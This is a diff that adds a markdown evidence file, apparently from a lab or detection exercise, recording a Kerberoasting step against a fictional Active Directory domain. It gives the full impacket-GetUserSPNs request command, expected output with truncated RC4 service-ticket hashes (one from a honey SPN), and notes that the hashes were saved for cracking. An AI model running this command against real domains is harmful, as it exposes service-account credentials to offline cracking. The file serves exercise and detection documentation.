@@ -1,0 +1,25 @@
+# Evidence: TGS Ticket Request Output
+
+## Command Executed
+```bash
+impacket-GetUserSPNs corp.chakravyuh.local/pnair -dc-ip 192.168.10.10 -request
+```
+
+## Expected Output
+```
+Impacket v0.12.0 - Copyright 2023 Fortra
+
+[*] Getting TGS for SPN MSSQLSvc/srv-01.corp.chakravyuh.local:1433
+$krb5tgs$23$*svc.sqlsvc$CORP.CHAKRAVYUH.LOCAL$...<hash truncated>...
+
+[*] Getting TGS for SPN MSSQLsSvc/SQLPROD01.corp.chakravyuh.local:1433
+$krb5tgs$23$*svc.sqlreport$CORP.CHAKRAVYUH.LOCAL$...<hash truncated>...
+
+[*] Total TGS tickets retrieved: 2
+```
+
+## Analysis
+- Hash format `$krb5tgs$23$` confirms RC4-HMAC encryption (etype 23 = 0x17)
+- Two tickets retrieved: one for legitimate SPN, one for honey SPN
+- The `23` in the hash format indicates RC4 encryption — the vulnerability
+- Both hashes saved to `hashes.txt` for cracking
